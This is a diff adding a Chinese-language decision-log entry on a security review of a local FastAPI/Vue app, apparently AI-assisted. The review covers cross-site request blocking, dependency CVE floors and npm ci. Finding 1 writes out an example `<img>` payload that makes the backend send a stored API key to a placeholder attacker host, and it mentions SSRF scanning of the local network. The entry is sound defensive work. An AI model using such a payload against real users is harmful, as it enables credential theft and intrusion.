@@ -18,6 +18,29 @@
 
 ## 紀錄
 
+### D-068　第三次安全檢查：擋其他網站觸發的讀取、相依套件安全下限、啟動器改用 npm ci
+- 日期：2026-12-12
+- 角色：【BE 小核】、【QA 小測】、【DevOps 小維】
+- 關聯：D-067（Origin 檢查）、D-059（思考能力查詢）、P-15（自架金鑰可配請求網址）；CLAUDE.md #1、#6、#14
+- 問題（PO 2026-12-12）：「那你可以在幫找有沒有程式漏洞的嗎?」
+- 檢查範圍：後端全部 API 與 services、`core/security.py`、前端會顯示外部內容的地方（Markdown、搜尋來源連結、附圖）、相依套件（`requirements.txt` 與 `.venv` 實際安裝版本、`package-lock.json`）、`setup.bat`／`setup_tasks.py`、`pack.bat`／`pack_code.py`、`launcher.py`、`backup_db.py`、上傳與存檔流程。
+- 決定（AI 未執行測試、未呼叫真實 API，待 PO 執行）：
+  1. **【高】其他網站可以用 GET 讓後端去連任意網址，自架金鑰可能被送出**：D-067 只擋寫入請求，理由是「GET 只是讀取」。但 `GET /api/thinking-models/check?model=&api_key_id=&base_url=` 在真實模式會讓後端去連 `base_url` 的 `/api/v1/models`、`/api/show`、`/props`，而且自架類型（custom／openai）且沒綁網址的金鑰依 P-15 會採用請求帶的網址，解密後放在 `Authorization: Bearer` 送出。使用者開著的任何網頁只要放一個 `<img src="http://127.0.0.1:8000/api/thinking-models/check?model=x&api_key_id=1&base_url=http://攻擊者/v1">`（或經 Vite proxy 的 5173）就能觸發：瀏覽器不讓對方讀回應，但請求已執行，金鑰就送到對方伺服器；沒有金鑰時也能拿使用者的電腦去掃區域網路（SSRF）。改法：`OriginGuardMiddleware` 對 `/api/` 底下（`/api/health` 除外）的**所有方法**都檢查：瀏覽器標示 `Sec-Fetch-Site: cross-site`，或帶了不是本機介面的 `Origin`，一律回 403 `CROSS_SITE_BLOCKED`。本機介面自己送的（same-origin）、網址列直接開的（none）、命令列／啟動器／測試（沒有這些標頭）照常。順帶讓附圖、金鑰清單、對話內容、CSV 匯出也不能被其他網站觸發讀取。
+  2. **【低】相依套件安全下限**：`.venv` 目前裝的版本都已修補（python-multipart 0.0.32、torch 2.14.1、pillow 12.3.0），但 `requirements.txt` 的下限偏低，而 `.venv` 是用 `--system-site-packages` 建的：新電腦的系統 Python 若已有舊版，pip 會直接沿用舊版不升級。下限改為 `python-multipart>=0.0.22`（CVE-2024-53981、CVE-2026-24486）、`torch>=2.6.0`（CVE-2025-32434）、`pillow>=12.1.1`（CVE-2026-25990）。已裝的版本都符合，不需要重裝。
+  3. **【低】啟動器裝前端套件改用 `npm ci`**：`launcher.py` 原本用 `npm install`，可能自動換成版本範圍內較新的套件並改寫 `package-lock.json`（供應鏈風險）。有 `package-lock.json` 時改用 `npm ci`（完全照鎖定版本），失敗才退回 `npm install`，與 `setup_tasks.py` 一致。只有 `package.json` 變動或沒有 `node_modules` 時才會執行。
+- 檢查過、這次不改：
+  - **Starlette 0.46.2 已知弱點**（CVE-2025-62727 Range 標頭 DoS、CVE-2026-48710 Host 標頭、CVE-2026-48817 HTTPEndpoint、CVE-2026-48818 StaticFiles UNC、CVE-2026-54282 路徑重組）：修補版本是 Starlette 1.x，要連 FastAPI 一起大升級。本專案沒用 StaticFiles、HTTPEndpoint，也不信任 `request.url` 的主機名稱；唯一相關的是附圖下載的 `FileResponse`（Range），只綁 127.0.0.1，第 1 點後其他網站也送不進來。風險低，建議之後另開一筆升級 FastAPI／Starlette 並跑全量測試。
+  - `cryptography<45`（44.0.3）：CVE-2026-26007 只影響二元曲線的 EC 公鑰，本專案只用 Fernet，不受影響。
+  - 前端套件（dompurify 3.5.0、markdown-it 14.3.3、vite 6.4.6、vue 3.5.46 等）為近期版本；Vite 只綁 127.0.0.1。
+  - 前端：Markdown 由 DOMPurify 過濾且停用圖片（D-065）；搜尋來源連結前後端都只收 http(s)；思考內容純文字顯示；沒有其他 `v-html`。
+  - 上傳與存檔：路徑穿越防護、副檔名／Content-Type／檔頭／像素檢查、伺服器產生檔名；沒有 `pickle`／`torch.load`／`trust_remote_code`；沒有字串組 SQL（setup 建帳號用參數化）。
+  - `pack_code.py`：擋 `.env`、`.cnf`、`.sql`、資料資料夾；`.git/config` 沒有夾帶帳密。
+  - 本機其他埠（例如 `localhost:3000`）的頁面仍可送請求（D-067 決定允許任何埠）；若擔心本機其他網頁程式被注入，可把 `TRUSTED_HOSTS` 檢查改成只認 `CORS_ORIGINS`，這次不改。
+- 測試：後端新增 `tests/test_api_security_d068.py`（T-68-01 ~ T-68-04）。
+- 風險：用其他網址開前端（不是 127.0.0.1／localhost）時，讀取也會被擋，需把該來源加進 `.env` 的 `CORS_ORIGINS`（與 D-067 相同）。很舊、不送 `Sec-Fetch-Site` 也不送 `Origin` 的瀏覽器擋不到 `<img>` 這類觸發。
+- 替代方案：只在 `/api/thinking-models/check` 拒絕請求帶的網址（其他 GET 仍可被觸發讀取，不採用）；改成 POST（前端與測試要一起改，效果相同，不採用）。
+- PO 狀態：PO 提出；2026-12-12 PO 測試通過（`test_api_security_d068.py`、`test_api_security_d067.py`、`test_thinking_support.py` 共 35 passed），全量測試待跑、待提交
+
 ### D-067　API 回應安全檢查：擋跨站請求、422 不回傳金鑰、安全標頭、CSV 與欄位長度
 - 日期：2026-12-12
 - 角色：【BE 小核】、【QA 小測】
